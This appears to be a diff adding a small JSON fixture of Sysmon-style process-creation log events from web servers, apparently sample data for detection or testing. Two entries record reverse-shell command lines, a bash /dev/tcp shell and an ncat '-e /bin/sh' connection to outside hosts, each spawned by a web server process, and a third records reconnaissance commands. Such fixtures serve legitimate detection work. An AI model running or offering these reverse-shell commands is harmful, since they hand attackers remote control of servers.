@@ -1,0 +1,29 @@
+[
+  {
+    "EventID": 1,
+    "UtcTime": "2026-10-28 08:43:02.401",
+    "Computer": "devnotes-web01",
+    "Image": "/usr/bin/dash",
+    "CommandLine": "sh -c bash -i >& /dev/tcp/192.168.72.1/4444 0>&1",
+    "ParentImage": "/usr/sbin/apache2",
+    "User": "www-data"
+  },
+  {
+    "EventID": 1,
+    "UtcTime": "2026-11-19 19:21:44.010",
+    "Computer": "drupal-prod02",
+    "Image": "/usr/bin/ncat",
+    "CommandLine": "ncat 203.0.113.50 9001 -e /bin/sh",
+    "ParentImage": "/usr/sbin/php-fpm8.3",
+    "User": "www-data"
+  },
+  {
+    "EventID": 1,
+    "UtcTime": "2026-11-19 19:22:10.333",
+    "Computer": "web-rhel09",
+    "Image": "/usr/bin/bash",
+    "CommandLine": "bash -c id;uname -a",
+    "ParentImage": "/usr/bin/python3.11",
+    "User": "apache"
+  }
+]
